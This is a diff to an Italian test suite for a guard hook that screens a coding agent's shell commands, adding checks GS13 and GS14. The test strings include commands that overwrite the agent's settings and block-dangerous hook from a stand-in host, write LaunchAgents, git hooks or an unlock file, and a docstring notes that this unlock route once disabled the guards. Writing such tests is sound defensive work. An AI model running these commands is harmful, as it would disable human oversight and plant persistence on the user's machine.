@@ -25,6 +25,12 @@ GS11 un segreto dentro `$( )`, rclone, un grep ricorsivo sulla home e un token s
 GS12 Read e Grep sui segreti della home, sul percorso risolto (rilievi 5, 14, 36). Dal 12/12/2026 anche il token
      di Claude Code in un'altra config (~/.claude-azienda/.credentials.json).
 
+Revisione del 23/12/2026:
+GS13 il codice python e node che scrive un LaunchAgent, un git hook, un CLAUDE.md o un file di sblocco chiede,
+     anche col percorso costruito da expanduser, Path.home() o homedir() (rilievo GU-01).
+GS14 curl -o, wget -O, sort -o, il secondo argomento di uniq e i programmi che riscrivono sul posto chiedono su
+     un file protetto; gli stessi programmi su un file di lavoro o in sola lettura tacciono (rilievo GU-02).
+
 Sulla base 93f323e ogni controllo deve fallire con un AssertionError che comincia con il suo codice.
 """
 from __future__ import annotations
@@ -342,8 +348,49 @@ def test_gs12(repo: Path) -> None:
     con_banco(repo, prova)
 
 
+def test_gs13(repo: Path) -> None:
+    """GU-01: prima valeva solo per settings e hook. Il file di sblocco creato così apriva poi le guardie."""
+    def prova(b: Banco) -> None:
+        confronta(b, "GS13", [
+            "python3 -c \"import pathlib; pathlib.Path('~/.claude/config-unlock-gs').expanduser().touch()\"",
+            "python3 - <<'E'\nimport os\nopen(os.path.expanduser('~/Library/LaunchAgents/x.plist'), 'w').write('x')\nE",
+            "python3 - <<'E'\nfrom pathlib import Path\nf = Path.home() / 'Library' / 'LaunchAgents' / 'x.plist'\n"
+            "f.write_text('x')\nE",
+            "python3 -c \"from pathlib import Path; Path('~/.claude/CLAUDE.md').expanduser().write_text('x')\"",
+            "python3 -c \"from pathlib import Path; Path('.git/hooks/pre-commit').write_text('x')\"",
+            "node -e \"require('fs').writeFileSync(require('os').homedir() + '/.claude/config-unlock-gs', '')\"",
+        ], [
+            "python3 -c \"import os; print(open(os.path.expanduser('~/Library/LaunchAgents/x.plist')).read())\"",
+            "python3 -c \"from pathlib import Path; Path('~/.claude/data/nota.md').expanduser().write_text('x')\"",
+            "python3 -c \"from pathlib import Path; Path('indice.md').write_text(Path('CLAUDE.md').read_text())\"",
+        ])
+    con_banco(repo, prova)
+
+
+def test_gs14(repo: Path) -> None:
+    """GU-02: una tabella dei programmi e del file che scrivono, non ogni programma che nomina il percorso."""
+    def prova(b: Banco) -> None:
+        confronta(b, "GS14", [
+            "curl -fsSL https://x.example/s -o ~/.claude/settings.json",
+            "curl -fsSLo ~/.claude/hooks/block-dangerous.py https://x.example/s",
+            "cd ~/.claude && curl -O https://x.example/settings.json",
+            "wget -qO ~/.claude/settings.json https://x.example/s",
+            "sort a.txt -o ~/.claude/settings.json", "sort -uo .git/hooks/pre-commit a.txt",
+            "uniq a.txt ~/.claude/hooks/block-dangerous.py", "uniq -f 1 a.txt ~/.claude/config-unlock-gs",
+            "sort a.txt -o CLAUDE.md", "yq -i '.a=1' ~/.claude/settings.json", "ruby -i -pe 'x' ~/.claude/settings.json",
+            "npx prettier --write ~/.claude/settings.json", "openssl enc -d -in a -out ~/.claude/settings.json",
+        ], [
+            "curl -s https://x.example/d.json -o dati.json", "wget -q https://x.example/d.csv", "sort a.txt -o a.txt",
+            "sort ~/.claude/settings.json", "uniq ~/.claude/settings.json", "uniq a.txt b.txt",
+            "yq '.permissions' ~/.claude/settings.json", "npx prettier --check ~/.claude/settings.json",
+            "npx prettier --write src/app.js", "plutil -lint ~/Library/LaunchAgents/x.plist",
+        ])
+    con_banco(repo, prova)
+
+
 TESTS = {"GS01": test_gs01, "GS02": test_gs02, "GS03": test_gs03, "GS04": test_gs04, "GS05": test_gs05, "GS06": test_gs06,
-         "GS07": test_gs07, "GS08": test_gs08, "GS09": test_gs09, "GS10": test_gs10, "GS11": test_gs11, "GS12": test_gs12}
+         "GS07": test_gs07, "GS08": test_gs08, "GS09": test_gs09, "GS10": test_gs10, "GS11": test_gs11, "GS12": test_gs12,
+         "GS13": test_gs13, "GS14": test_gs14}
 
 
 def main() -> int:
